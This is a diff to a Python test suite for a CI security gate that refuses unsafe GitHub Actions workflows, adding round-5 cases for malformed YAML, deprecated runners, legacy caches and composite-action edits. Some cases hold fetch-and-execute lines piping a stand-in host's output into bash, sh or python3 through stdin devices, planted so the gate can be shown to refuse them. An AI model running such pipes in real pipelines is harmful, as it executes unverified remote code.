@@ -1,5 +1,5 @@
 #!/usr/bin/env python3
-"""Kill-tests for check_workflow_triggers.py failure modes 6-10.
+"""Kill-tests for check_workflow_triggers.py, failure modes 1-10.
 
 Each case copies the repo's .github into a temp dir, plants ONE edit (or one
 set of edits), runs the gate there, and requires the expected outcome: a
@@ -11,9 +11,21 @@ would be vacuous.
 The cases include every bypass the reviews found, each of which exited 0 on
 the gate as it then stood: "review 1" / "review 2" (2026-11-03/04), the 32
 attacks of the third review's attack3.py (A01-A32, as planted; A04 and A29
-are harmless and ACCEPT), the round-4 plan's variants (X1-X18) and round-4
-hardening cases (N..). The suite is meant to FAIL against an older gate:
-run it with --gate PATH to measure that.
+are harmless and ACCEPT), the round-4 plan's variants (X1-X18), round-4
+hardening cases (N..), and round 5 (M.., C-202): one REFUSE case for every
+refusal branch the fourth review found no case for (modes 1-5, LEGACY-CACHE,
+the container/services and version-input expression arms, `rustup
+self|update`, the composite's top-level and `runs` keys, an unknown
+setup-ocaml-env input, a non-string `uses:` and a non-scalar key), plus the
+holes that review found (a bare CR, a stdin device as a script, missing
+package managers, `docker container pull`) and C-202's new arms
+(DISPATCHABLE, DEPRECATED-RUNNER), and C-203's composite edits (opam's
+sandbox disabled explicitly, no bubblewrap, no `if:` on the opam step).
+Modes 1, 4 and 5 are also killed by mutating the real files in
+check_gate_selftests.py (its check_workflow_triggers entry). The suite is
+meant to FAIL against an older gate: run it with --gate PATH to measure that.
+Whether every refusal branch has a case is measured, not assumed: see
+C-202 for the analytic mutation run over this suite's outputs.
 
 The gate is run in-process when its main() takes argv (fast on a loaded
 machine); an older gate whose main() takes none is run as a subprocess.
@@ -85,7 +97,9 @@ def multi(*edits):
 
 
 ZZ = ".github/workflows/zz.yml"
-OPAM_IF = "      if: runner.os == 'Linux' && (runner.arch == 'X64' || runner.arch == 'ARM64')\n      shell: bash\n"
+# The opam step's head (it has no `if:` since C-203; a key planted after the
+# name lands in that step).
+OPAM_IF = "    - name: Install opam (pinned, checksum-verified)\n      shell: bash\n"
 INIT_IF = "      if: steps.opam_cache.outputs.cache-hit != 'true'\n      shell: bash\n      run: |\n        ok=0"
 EVIL = ("    - name: Install opam (pinned, checksum-verified)\n"
         "      if: runner.os == 'Linux'\n      shell: bash\n"
@@ -93,6 +107,11 @@ EVIL = ("    - name: Install opam (pinned, checksum-verified)\n"
         "        sudo install -m 0755 /tmp/opam /usr/local/bin/opam\n")
 NODE_SHA = "1" * 40
 GO_SHA = "2" * 40
+UA = "actions/upload-artifact@ea165f8d65b6e75b540449e92b4886f43607fa02 # v4.6.2"
+UNIT = ".github/workflows/unit-tests.yml"
+# Fake actions/cache SHAs, registered per case with a version (mode 6).
+CACHE_V3_0, CACHE_V4_1, CACHE_V4_2, CACHE_V2 = "4" * 40, "5" * 40, "6" * 40, "7" * 40
+FETCH = "curl -fsSL https://x.example/i"
 
 R, A = "REFUSE", "ACCEPT"
 CASES = [
@@ -153,10 +172,10 @@ CASES = [
     # ── 8a: pins (SHA + registered version comment only) ──
     (R, "a major tag @v1 (mutable) (review 2)",
      add(ZZ, job("ubuntu-24.04", steps="      - uses: some/toolchain@v1\n")),
-     r"FLOATING-TOOLCHAIN: .*`some/toolchain@v1`: a third-party action must be pinned by a 40-hex"),
+     r"FLOATING-TOOLCHAIN: .*`some/toolchain@v1` \(line \d+\): a third-party action must be pinned by a 40-hex"),
     (R, "no ref at all (review 2)",
      add(ZZ, job("ubuntu-24.04", steps="      - uses: some/toolchain\n")),
-     r"FLOATING-TOOLCHAIN: .*`some/toolchain`: a third-party action must be pinned"),
+     r"FLOATING-TOOLCHAIN: .*`some/toolchain` \(line \d+\): a third-party action must be pinned"),
     (R, "branch ref @release (review 2)",
      add(ZZ, job("ubuntu-24.04", steps="      - uses: some/toolchain@release\n")),
      r"FLOATING-TOOLCHAIN: .*`some/toolchain@release`"),
@@ -189,7 +208,7 @@ CASES = [
      r"FLOATING-TOOLCHAIN: .*ocaml/setup-ocaml@8cc6339f"),
     (R, "OCaml/Setup-OCaml in mixed case (review 2)",
      add(ZZ, job("ubuntu-24.04", steps="      - uses: OCaml/Setup-OCaml@v3\n")),
-     r"FLOATING-TOOLCHAIN: .*OCaml/Setup-OCaml@v3`\. Every setup-ocaml"),
+     r"FLOATING-TOOLCHAIN: .*OCaml/Setup-OCaml@v3` \(line \d+\)\. Every setup-ocaml"),
     (R, "docker:// by tag (review 2)",
      add(ZZ, job("ubuntu-24.04", steps="      - uses: docker://ocaml/opam:latest\n")),
      r"FLOATING-TOOLCHAIN: .*docker://ocaml/opam:latest` \(line \d+\): a docker image must be pinned"),
@@ -217,9 +236,17 @@ CASES = [
          ('        echo "${sum}  ${RUNNER_TEMP}/opam" | sha256sum -c -\n        sudo install -m 0755 "${RUNNER_TEMP}/opam" /usr/local/bin/opam\n',
           '        sudo install -m 0755 "${RUNNER_TEMP}/opam" /usr/local/bin/opam\n        echo "${sum}  ${RUNNER_TEMP}/opam" | sha256sum -c -\n')),
      r"COMPOSITE-NOT-CANONICAL: .*step 2 .* in \['run'\]"),
-    (R, "the opam step without its OS/arch guard",
-     sub(COMPOSITE, ("      if: runner.os == 'Linux' && (runner.arch == 'X64' || runner.arch == 'ARM64')\n", "")),
+    (R, "the opam step given back an `if:` that skips it off X64 (C-203)",
+     sub(COMPOSITE, (OPAM_IF, OPAM_IF.replace("      shell: bash\n",
+                                              "      if: runner.arch == 'X64'\n      shell: bash\n"))),
      r"COMPOSITE-NOT-CANONICAL: .*step 2 .* in \['if'\]"),
+    (R, "opam's sandbox state left to the prompt again: --disable-sandboxing dropped (C-203)",
+     sub(COMPOSITE, ("opam init --bare --no-setup --disable-sandboxing default",
+                     "opam init --bare --no-setup default")),
+     r"COMPOSITE-NOT-CANONICAL: .*step 5 `Initialise opam and the OCaml switch \(cache miss\)` differs .* in \['run'\]"),
+    (R, "the opam step's unsupported-runner arm dropped (C-203)",
+     sub(COMPOSITE, ('          *) echo "::error::[setup-ocaml-env] no pinned opam for ${RUNNER_OS}/${RUNNER_ARCH} (Linux X64 and ARM64 only)"; exit 1 ;;\n', "")),
+     r"COMPOSITE-NOT-CANONICAL: .*step 2 .* in \['run'\]"),
     (R, "opam pin loosened to a minor version",
      sub(COMPOSITE, ('OPAM_VERSION: "2.6.1"', 'OPAM_VERSION: "2.6"')),
      r"FLOATING-TOOLCHAIN: .*must set exactly .*each exact"),
@@ -264,7 +291,7 @@ CASES = [
      None),
     (R, "A05 remote reusable workflow @tag (review 3)",
      add(ZZ, "name: p\non: workflow_dispatch\njobs:\n  p:\n    uses: evil/repo/.github/workflows/x.yml@v1\n"),
-     r"FLOATING-TOOLCHAIN: .*`evil/repo/\.github/workflows/x\.yml@v1`: a third-party action must be pinned"),
+     r"FLOATING-TOOLCHAIN: .*`evil/repo/\.github/workflows/x\.yml@v1` \(line \d+\): a third-party action must be pinned"),
     (R, "A06 container: image by tag (review 3)",
      add(ZZ, wf("      - run: opam --version\n", jextra="    container: ocaml/opam:latest\n")),
      r"FLOATING-IMAGE: .*job `planted` container `ocaml/opam:latest` is not pinned by digest"),
@@ -355,7 +382,7 @@ CASES = [
      r"input `check-latest` is not in this gate's allow-list"),
     (R, "A32 setup-node lts/*, as planted: an unregistered SHA (review 3)",
      add(ZZ, wf("      - uses: actions/setup-node@0000000000000000000000000000000000000000 # v4.0.0\n        with:\n          node-version: lts/*\n")),
-     r"FLOATING-TOOLCHAIN: .*actions/setup-node@0{40}`, a SHA not recorded"),
+     r"FLOATING-TOOLCHAIN: .*actions/setup-node@0{40}` \(line \d+\), a SHA not recorded"),
     (R, "A32 / X16 setup-node REGISTERED, node-version lts/* (review 3, for the right reason)",
      multi(reg("actions/setup-node", NODE_SHA, "v4.4.0"),
            add(ZZ, wf(f"      - uses: actions/setup-node@{NODE_SHA} # v4.4.0\n        with:\n          node-version: lts/*\n"))),
@@ -594,6 +621,222 @@ CASES = [
                      "          opam pin --no-action add \"$(basename \"$f\" .opam).dev\" .\n"
                      "        done\n        opam config report\n", "")),
      r"COMPOSITE-NOT-CANONICAL: .* has 8 steps; CANON_COMPOSITE has 9"),
+
+    # ═══ round 5 (C-202): a case for every refusal branch that had none ═══
+    # Modes 1-3: what this gate was first written for.
+    (R, "M01 ORPHANED: the required unit-tests job renamed (round 5)",
+     sub(UNIT, ("jobs:\n  unit-tests:\n", "jobs:\n  unit-tests-renamed:\n")),
+     r"ORPHANED: required context 'unit-tests' is published by no job"),
+    (R, "M02 AMBIGUOUS: a second workflow declares the required spec-drift job (round 5)",
+     add(ZZ, "name: planted\non: pull_request\njobs:\n  spec-drift:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: echo\n"),
+     r"AMBIGUOUS: required context 'spec-drift' is declared by 2 workflows"),
+    (R, "M03 DUPLICATED: unit-tests push un-scoped (PR #531) (round 5)",
+     sub(UNIT, ("  push:\n    branches: [main]\n", "  push:\n")),
+     r"DUPLICATED: 'unit-tests' is published by a workflow with an unfiltered `push:`"),
+    (R, "M04 DUPLICATED: flow-style `on: [push, pull_request]` on a required job (round 5)",
+     add(ZZ, "name: planted\non: [push, pull_request]\njobs:\n  spec-drift:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: echo\n"),
+     (r"AMBIGUOUS: required context 'spec-drift'",
+      r"DUPLICATED: 'spec-drift' is published by a workflow with an unfiltered `push:`")),
+    # Mode 1b (C-202).
+    (R, "M05 DISPATCHABLE: workflow_dispatch on the required unit-tests workflow (round 5)",
+     sub(UNIT, ("  pull_request:\n", "  workflow_dispatch:\n  pull_request:\n")),
+     r"DISPATCHABLE: required context 'unit-tests' is published by \.github/workflows/unit-tests\.yml, which has a `workflow_dispatch:` trigger"),
+    (R, "M06 DISPATCHABLE: `on: workflow_dispatch` (a string) on a required job (round 5)",
+     add(ZZ, "name: planted\non: workflow_dispatch\njobs:\n  perf-ci:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: echo\n"),
+     (r"AMBIGUOUS: required context 'perf-ci'",
+      r"DISPATCHABLE: required context 'perf-ci' is published by \.github/workflows/zz\.yml")),
+    (R, "M07 DISPATCHABLE: flow-style trigger list (round 5)",
+     add(ZZ, "name: planted\non: [pull_request, workflow_dispatch]\njobs:\n  format:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: echo\n"),
+     r"DISPATCHABLE: required context 'format' is published by \.github/workflows/zz\.yml"),
+    # Mode 4 and mode 5.
+    (R, "M08 SILENT-RETRY: a bounded retry loop with no exhaustion guard (round 5)",
+     add(ZZ, wf("      - run: |\n          for i in 1 2 3; do\n            curl -fsS https://example.com/health && break\n            sleep 5\n          done\n")),
+     r"SILENT-RETRY: \.github/workflows/zz\.yml :: planted :: step 0, line 1 of its `run:` block"),
+    (A, "M09 the same retry loop with a flag and `exit 1` after it (round 5)",
+     add(ZZ, wf("      - run: |\n          ok=0\n          for i in 1 2 3; do\n            curl -fsS https://example.com/health && { ok=1; break; }\n            sleep 5\n          done\n          if [ \"$ok\" -ne 1 ]; then exit 1; fi\n")),
+     None),
+    (R, "M10 a continue-on-error `uses:` with no retry twin (round 5)",
+     add(ZZ, wf(f"      - name: attempt 1\n        id: a1\n        continue-on-error: true\n        uses: {UA}\n        with:\n          name: a\n")),
+     r"step 'attempt 1' is continue-on-error, so its failure is SWALLOWED"),
+    (R, "M11 a `uses:` retry pair whose `with:` blocks drifted (round 5)",
+     add(ZZ, wf(f"      - name: attempt 1\n        id: a1\n        continue-on-error: true\n        uses: {UA}\n        with:\n          name: a\n"
+                f"      - name: attempt 2\n        if: steps.a1.outcome == 'failure'\n        uses: {UA}\n        with:\n          name: b\n")),
+     r"the two `actions/upload-artifact@ea165f8d\w+` attempts have DRIFTED"),
+    # Mode 6: the cache client's version, by the registry (boundaries v3.4.0 / v4.2.0).
+    (R, "M12 LEGACY-CACHE: actions/cache registered as v3.0.0 (round 5)",
+     multi(reg("actions/cache", CACHE_V3_0, "v3.0.0"),
+           add(ZZ, wf(f"      - uses: actions/cache@{CACHE_V3_0} # v3.0.0\n        with:\n          path: x\n          key: k\n"))),
+     r"LEGACY-CACHE: \.github/workflows/zz\.yml uses `actions/cache@4{40} # v3\.0\.0` \(line \d+\), which talks to GitHub's retired legacy cache service"),
+    (R, "M13 LEGACY-CACHE: actions/cache v4.1.0, just below the v4 floor (round 5)",
+     multi(reg("actions/cache", CACHE_V4_1, "v4.1.0"),
+           add(ZZ, wf(f"      - uses: actions/cache@{CACHE_V4_1} # v4.1.0\n        with:\n          path: x\n          key: k\n"))),
+     r"LEGACY-CACHE: .*`actions/cache@5{40} # v4\.1\.0`"),
+    (A, "M14 actions/cache v4.2.0, the v4 floor itself (round 5)",
+     multi(reg("actions/cache", CACHE_V4_2, "v4.2.0"),
+           add(ZZ, wf(f"      - uses: actions/cache@{CACHE_V4_2} # v4.2.0\n        with:\n          path: x\n          key: k\n"))),
+     None),
+    (R, "M15 LEGACY-CACHE: actions/cache/restore on a bare v2 (round 5)",
+     multi(reg("actions/cache", CACHE_V2, "v2"),
+           add(ZZ, wf(f"      - uses: actions/cache/restore@{CACHE_V2} # v2\n        with:\n          path: x\n          key: k\n"))),
+     r"LEGACY-CACHE: .*`actions/cache/restore@7{40} # v2`"),
+    # Mode 7: an image announced for retirement (C-202).
+    (R, "M16 DEPRECATED-RUNNER: a job on ubuntu-22.04 (round 5)",
+     add(ZZ, job("ubuntu-22.04")),
+     r"DEPRECATED-RUNNER: \.github/workflows/zz\.yml job 'planted' runs on `ubuntu-22\.04`.*unsupported from 2027-04-17"),
+    (R, "M17 DEPRECATED-RUNNER: Ubuntu-22.04-ARM through a matrix, mixed case (round 5)",
+     add(ZZ, job("${{ matrix.os }}", "    strategy:\n      matrix:\n        os: [ubuntu-24.04, Ubuntu-22.04-ARM]\n")),
+     r"DEPRECATED-RUNNER: .*runs on `Ubuntu-22\.04-ARM`"),
+    (R, "M18 the required build job back on ubuntu-22.04 (round 5)",
+     sub(".github/workflows/ci.yml", ("    runs-on: ubuntu-24.04   # not 22.04: see `format` (C-202)\n", "    runs-on: ubuntu-22.04\n")),
+     r"DEPRECATED-RUNNER: \.github/workflows/ci\.yml job 'build' runs on `ubuntu-22\.04`"),
+    # 8a.
+    (R, "M19 a bare CR line break, which only YAML 1.1 reads (round 5)",
+     add(ZZ, wf(f"      - uses: {CO}\n").replace("steps:\n", "steps:\r")),
+     r"YAML-AMBIGUOUS: \.github/workflows/zz\.yml contains a NEL, LS, PS or bare CR"),
+    (A, "M20 CRLF line endings, which both YAML versions read alike (round 5)",
+     add(ZZ, wf(f"      - uses: {CO}\n").replace("\n", "\r\n")),
+     None),
+    (R, "M21 a workflow that is not UTF-8 (round 5)",
+     add(ZZ, wf("      - run: echo caf\xe9\n").encode("latin-1")),
+     r"FAIL: \.github/workflows/zz\.yml is not valid UTF-8 YAML"),
+    (R, "M22 a `uses:` whose value is a YAML list (round 5)",
+     add(ZZ, wf("      - uses:\n          - actions/checkout@v4\n")),
+     r"UNSCANNED-USES: \.github/workflows/zz\.yml line \d+: a `uses:` value that is not a string"),
+    (R, "M23 a non-scalar (complex) mapping key (round 5)",
+     add(ZZ, wf("      - run: echo\n        ? [a, b]\n        : x\n")),
+     r"YAML-AMBIGUOUS: \.github/workflows/zz\.yml line \d+: a non-scalar mapping key"),
+    # 8b and 8d: expressions the gate cannot resolve.
+    (R, "M24 container: an unresolvable expression (round 5)",
+     add(ZZ, wf("      - run: echo\n", jextra="    container: ${{ inputs.img }}\n")),
+     r"FLOATING-IMAGE: .*job `planted` container `\$\{\{ inputs\.img \}\}` is an expression this gate cannot resolve"),
+    (R, "M25 a services image from an unresolvable expression (round 5)",
+     add(ZZ, wf("      - run: echo\n", jextra="    services:\n      db:\n        image: ${{ inputs.db }}\n")),
+     r"FLOATING-IMAGE: .*service `db` `\$\{\{ inputs\.db \}\}` is an expression this gate cannot resolve"),
+    (R, "M26 python-version from an unresolvable expression (round 5)",
+     add(ZZ, wf(f"      - uses: {SP}\n        with:\n          python-version: ${{{{ inputs.py }}}}\n")),
+     r"`actions/setup-python` \(line \d+\) input `python-version: \$\{\{ inputs\.py \}\}` is an expression this gate cannot resolve"),
+    # 8e.
+    (R, "M27 `rustup self update` and `rustup update` (round 5)",
+     add(ZZ, wf("      - run: rustup self update\n      - run: rustup update\n")),
+     (r"`rustup self` moves the toolchain or rustup itself",
+      r"`rustup update` moves the toolchain or rustup itself")),
+    # 8f: a stdin device given as the script (the fourth review's P08/P11).
+    (R, "M28 curl | bash /dev/stdin (round 5)",
+     add(ZZ, wf(f"      - run: {FETCH} | bash /dev/stdin\n")),
+     r"FETCH-EXEC: .*pipes fetched text into `bash`"),
+    (R, "M29 python3 /dev/stdin, sh /proc/self/fd/0, bash -- /dev/fd/0 (round 5)",
+     add(ZZ, wf(f"      - run: {FETCH} | python3 /dev/stdin\n"
+                "      - run: wget -qO- https://x.example/i | sh /proc/self/fd/0\n"
+                f"      - run: {FETCH} | bash -- /dev/fd/0\n")),
+     (r"pipes fetched text into `python3`", r"pipes fetched text into `sh`",
+      r"pipes fetched text into `bash`")),
+    (R, "M30b a stdin device spelled another way: //dev/./stdin, /proc/$$/fd/0 (round 5)",
+     add(ZZ, wf(f"      - run: {FETCH} | bash //dev/./stdin\n"
+                f"      - run: {FETCH} | sh /proc/$$/fd/0\n")),
+     (r"pipes fetched text into `bash`", r"pipes fetched text into `sh`")),
+    (A, "M30 curl | bash ./script.sh: the program is a file, stdin is its data (round 5)",
+     add(ZZ, wf(f"      - run: {FETCH} | bash ./scripts/consume.sh\n")),
+     None),
+    # 9a.
+    (R, "M31 composite: an extra top-level key (round 5)",
+     sub(COMPOSITE, ("author: Internal\n", "author: Internal\nevil: x\n")),
+     r"COMPOSITE-NOT-CANONICAL: .*top-level keys \[.*'evil'"),
+    (R, "M32 composite: a key added under `runs` (round 5)",
+     sub(COMPOSITE, ("  using: composite\n", "  using: composite\n  post-if: always()\n")),
+     r"COMPOSITE-NOT-CANONICAL: .*runs keys \['post-if', 'steps', 'using'\] / using `composite` differ from the canonical"),
+    # 9b.
+    (R, "M33 setup-ocaml-env given an unknown input (round 5)",
+     add(ZZ, wf(f"      - uses: {CO}\n      - uses: {SOE}\n        with:\n          bogus: x\n")),
+     r"SOE-CALL: .*job `planted` passes unknown input `bogus` to setup-ocaml-env"),
+    # 9d: package managers the fourth review found missing from PM_WORD.
+    (R, "M34 opam via dnf5, eopkg, slackpkg and swupd (round 5)",
+     add(ZZ, wf("      - run: sudo dnf5 install -y opam\n      - run: sudo eopkg install -y opam\n"
+                "      - run: sudo slackpkg install opam\n      - run: sudo swupd bundle-add opam\n")),
+     (r"a `dnf5` command names opam", r"a `eopkg` command names opam",
+      r"a `slackpkg` command names opam", r"a `swupd` command names opam")),
+    # Shapes the walkers assume, each refused rather than skipped. GitHub
+    # rejects most of these files, so they are defensive; each still gets a
+    # case, or a refactor could delete the branch with every test green.
+    (R, "M35 a job whose `steps` is not a list (round 5)",
+     add(ZZ, "name: planted\non: pull_request\njobs:\n  planted:\n    runs-on: ubuntu-24.04\n    steps: nope\n"),
+     r"YAML-AMBIGUOUS: .*job `planted` steps is not a list"),
+    (R, "M36 a step whose `run` is not a string (round 5)",
+     add(ZZ, wf("      - run: [a, b]\n")),
+     r"YAML-AMBIGUOUS: .*job `planted` step 1 `run` is not a string"),
+    (R, "M37 job and workflow `env:` that are not mappings (round 5)",
+     add(ZZ, wf("      - run: echo\n", pre="env: [A]\n", jextra="    env: nope\n")),
+     (r"YAML-AMBIGUOUS: .*job `planted` `env` is not a literal mapping",
+      r"YAML-AMBIGUOUS: .*workflow `env` is not a literal mapping")),
+    (R, "M38 an action file whose `runs` is not a mapping, and one whose `runs.steps` is not a list (round 5)",
+     multi(add(".github/actions/r1/action.yml", "name: r1\nruns: nope\n"),
+           add(".github/actions/r2/action.yml", "name: r2\nruns:\n  using: composite\n  steps: nope\n")),
+     (r"YAML-AMBIGUOUS: \.github/actions/r1/action\.yml: `runs` is not a mapping",
+      r"YAML-AMBIGUOUS: \.github/actions/r2/action\.yml: `runs\.steps` is not a list")),
+    (R, "M39 `defaults:` that is not a mapping (round 5)",
+     add(ZZ, wf("      - run: echo\n", pre="defaults: nope\n")),
+     r"SHELL: .*zz\.yml defaults is not a literal mapping"),
+    (R, "M40 `services:` that is not a mapping; a container with no image (round 5)",
+     add(ZZ, wf("      - run: echo\n", jextra="    services: nope\n    container:\n      options: --cpus 1\n")),
+     (r"FLOATING-IMAGE: .*job `planted`: `services` is not a literal mapping",
+      r"FLOATING-IMAGE: .*job `planted` container: no literal image")),
+    (R, "M41 job env that is not a mapping, in a job that calls setup-ocaml-env (round 5)",
+     add(ZZ, wf(f"      - uses: {CO}\n      - uses: {SOE}\n", jextra="    env: nope\n")),
+     r"SOE-ENV: .*job `planted` `env:` is not a literal mapping"),
+    (R, "M42 setup-ocaml-env `with:` that is not a mapping (round 5)",
+     add(ZZ, wf(f"      - uses: {CO}\n      - uses: {SOE}\n        with: nope\n")),
+     r"SOE-CALL: .*job `planted` setup-ocaml-env `with:` is not a literal mapping"),
+    (R, "M43 a registered action whose `with:` is not a mapping (round 5)",
+     add(ZZ, wf(f"      - uses: {SP}\n        with: nope\n")),
+     r"FLOATING-TOOLCHAIN: .*`actions/setup-python` \(line \d+\) `with:` is not a literal mapping"),
+    (R, "M44 a checkout before setup-ocaml-env whose `with:` is not a mapping (round 5)",
+     add(ZZ, wf(f"      - uses: {CO}\n        with: nope\n      - uses: {SOE}\n")),
+     r"PRE-SOE-STEP: .*step 1 \(checkout before setup-ocaml-env\) has \['with \(not a mapping\)'\]"),
+    (R, "M45 a runs-on group with no labels (round 5)",
+     add(ZZ, job("\n      group: big")),
+     r"FLOATING-RUNNER: .*runs on `<runs-on group with no labels>`"),
+    (R, "M46 a rust-toolchain file that cannot be read (round 5)",
+     link("rust-toolchain", "does-not-exist"),
+     r"FLOATING-TOOLCHAIN: rust-toolchain unreadable"),
+    (R, "M47 the composite deleted: nothing pins opam, and the floors fire (round 5)",
+     ("del", COMPOSITE, None),
+     (r"FLOATING-TOOLCHAIN: \.github/actions/setup-ocaml-env/action\.yml not found; nothing pins opam",
+      r"VACUOUS-SCAN: .*local actions \(8c\): 0 \(floor 1\)")),
+    (R, "M48 the composite with no `runs` mapping (round 5)",
+     sub(COMPOSITE, ("\nruns:\n  using: composite\n", "\nnoruns:\n  using: composite\n")),
+     r"COMPOSITE-NOT-CANONICAL: .*: no `runs` mapping"),
+    (R, "M49 the composite's runs.steps not a list (round 5)",
+     sub(COMPOSITE, ("  using: composite\n  steps:\n", "  using: composite\n  steps: nope\n  old_steps:\n")),
+     r"COMPOSITE-NOT-CANONICAL: .*: runs\.steps is not a list"),
+    (R, "M50 a local action path outside the repository (round 5)",
+     add(ZZ, wf("      - uses: ./../elsewhere\n")),
+     r"LOCAL-ACTION: .*`\./\.\./elsewhere` \(line \d+\): it does not name a path inside the repository"),
+    (R, "M51 a step's `uses` reached only through a `<<` merge key (round 5)",
+     add(ZZ, wf("      - <<: {uses: ocaml/setup-ocaml@v3}\n        name: merged\n")),
+     (r"YAML-ALIAS: .*a `<<` merge key",
+      r"UNSCANNED-USES: .*`uses: 'ocaml/setup-ocaml@v3'` was not found as a plain YAML node")),
+    (R, "M52 a workflow that is not a mapping (round 5)",
+     add(ZZ, "- just\n- a list\n"),
+     r"YAML-AMBIGUOUS: \.github/workflows/zz\.yml is not a mapping"),
+    (R, "M53 a workflow whose `jobs` is not a mapping (round 5; it crashed the gate)",
+     add(ZZ, "name: planted\non: pull_request\njobs: nope\n"),
+     r"YAML-AMBIGUOUS: \.github/workflows/zz\.yml: `jobs` is not a mapping"),
+    (R, "M54 a composite step whose `env` is not a mapping (round 5; it crashed the gate)",
+     sub(COMPOSITE, ("    - name: Install system packages (Linux)\n      if: runner.os == 'Linux'\n",
+                     "    - name: Install system packages (Linux)\n      if: runner.os == 'Linux'\n      env: nope\n")),
+     r"COMPOSITE-NOT-CANONICAL: .*step 1 `Install system packages \(Linux\)` differs .* in \['env'\]"),
+    # 8b: `container pull` (the fourth review's P01). docker 29.7 has no such
+    # subcommand, but the gate reads it as a pull, so an alias cannot slip by.
+    (R, "M55 docker container pull by tag (round 5)",
+     add(ZZ, wf("      - run: docker container pull ocaml/opam:latest\n")),
+     r"FLOATING-IMAGE: .*`docker container pull ocaml/opam:latest`"),
+    (A, "M56 docker container pull by digest (round 5)",
+     add(ZZ, wf(f"      - run: docker container pull ocaml/opam@sha256:{D64}\n")),
+     None),
+    # 9a: bubblewrap back in the base package set (C-203 removed it).
+    (R, "M57 composite: bubblewrap re-added to the base apt install (C-203)",
+     sub(COMPOSITE, ("        sudo apt-get install -y \\\n          $multilib \\\n",
+                     "        sudo apt-get install -y \\\n          bubblewrap \\\n          $multilib \\\n")),
+     r"COMPOSITE-NOT-CANONICAL: .*step 1 `Install system packages \(Linux\)` differs .* in \['run'\]"),
 ]
 
 
@@ -608,10 +851,17 @@ def apply_edit(root: Path, edit) -> str | None:
         return None
     if kind == "add":
         (root / name).parent.mkdir(parents=True, exist_ok=True)
-        (root / name).write_text(payload)
+        # bytes as given (M21); text with no newline translation (M19, M20)
+        data = payload if isinstance(payload, bytes) else payload.encode("utf-8")
+        (root / name).write_bytes(data)
         return None
     if kind == "link":
         os.symlink(payload, root / name)
+        return None
+    if kind == "del":
+        if not (root / name).is_file():
+            return f"{name} does not exist"
+        (root / name).unlink()
         return None
     if kind == "reg":
         f = root / REGISTRY
